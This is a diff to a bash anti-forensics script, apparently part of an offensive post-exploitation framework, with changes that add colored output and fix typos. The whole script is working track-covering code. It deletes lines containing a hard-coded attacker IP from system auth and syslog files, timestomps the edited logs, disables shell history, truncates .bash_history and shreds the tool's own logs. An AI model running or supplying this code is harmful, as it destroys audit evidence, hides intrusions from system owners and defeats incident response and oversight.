@@ -4,21 +4,21 @@ ATTACKER_IP="10.10.10.10" #Your IP Address
 LOG_FILES=("/var/log/auth.log" "/var/log/syslog" "/var/log/messages" "/var/log/secure")
 
 clean_logs(){
-	echo -e "\n[+] Commencing Selective Log Cleaning"
+	echo -e "\n${YELLOW}[+] Commencing Selective Log Cleaning${RESET}"
 
 	for log in "${LOG_FILES[@]}"; do
 		if [ -f "$log" ]; then
 			touch -r "$log" /tmp/.ref_time 2>/dev/null #Saving original time in reference for later over writing the updated time stamp of edited logs
 			sed -i "/$ATTACKER_IP/d" "$log" 2>/dev/null
 			touch -r /tmp/.ref_time "$log" 2>/dev/null #Rewriting the original timestamp
-			echo "[!] Cleaned & Timestomped: $log"
+			echo -e "${GREEN}[!] Cleaned & Timestomped: $log${RESET}"
 		fi
 	done
 	rm /tmp/.ref_time 2>/dev/null
 }
 
-clean_histoy(){
-	echo -e "\n[*] Manipulating Shell History"
+clean_history(){
+	echo -e "\n${YELLOW}[*] Manipulating Shell History${RESET}"
 	unset HISTFILE
 	export HISTSIZE=0
 	export HISTFILESIZE=0
@@ -26,19 +26,19 @@ clean_histoy(){
 		touch -r ~/.bash_history /tmp/.hist_ref 2>/dev/null
 		head -n -60 ~/.bash_history > ~/.bash_history.tmp && mv ~/.bash_history.tmp ~/.bash_history
 		touch -r /tmp/.hist_ref ~/.bash_history 2>/dev/null
-		rm /tmp/.hest_ref 2>/dev/null
-		echo "[!] Removed 60 lines from .bash_history & restored timestamp."
+		rm /tmp/.hist_ref 2>/dev/null
+		echo -e "${GREEN}[!] Removed 60 lines from .bash_history & restored timestamp.${RESET}"
 	fi
 }
 
 self_destruct_logs(){
-	echo -e"\n[*] Shredding Framework Logs"
+	echo -e "\n${YELLOW}[*] Shredding Framework Logs${RESET}"
 	if command -v shred >/dev/null; then
-		shred -u /tmp/.leap_logs/*.txt 2>/dev/null
+		shred -u "$LOG_DIR"/*.txt 2>/dev/null
 	else
-		rm -rf /tmp/.leap_logs/
+		rm -rf "$LOG_DIR"
 	fi
-	echo "[!] Temporary log directory destroyed"
+	echo -e "${GREEN}[!] Temporary log directory destroyed${RESET}"
 }
 
 clean_logs
